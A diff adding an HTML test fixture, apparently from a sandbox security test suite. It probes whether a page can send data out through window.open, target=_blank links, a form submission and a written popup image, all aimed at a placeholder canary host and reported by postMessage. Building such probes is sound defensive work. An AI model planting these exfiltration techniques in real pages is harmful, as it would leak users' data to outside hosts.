@@ -1,0 +1,10 @@
+<!-- t3-attack {"row": "Data leaves by window.open", "type": "html", "scripts": true, "attack": "window.open, target=_blank links and forms"} -->
+<script>const leak = (what) => top.postMessage({ probe: "leak", what: String(what) }, "*");</script>
+<a id="a" href="__CANARY__/blank-link" target="_blank" rel="opener">a</a>
+<form id="f" action="__CANARY__/blank-form" target="_blank"><input name="q" value="data"></form>
+<script>
+try { const w = window.open("__CANARY__/window-open"); if (w) leak("window.open returned a window"); } catch (e) {}
+try { const w = window.open("", "x"); if (w) { leak("window.open blank"); w.document.write("<img src='__CANARY__/popup-write'>"); } } catch (e) {}
+document.getElementById("a").click();
+try { document.getElementById("f").submit(); } catch (e) {}
+</script>
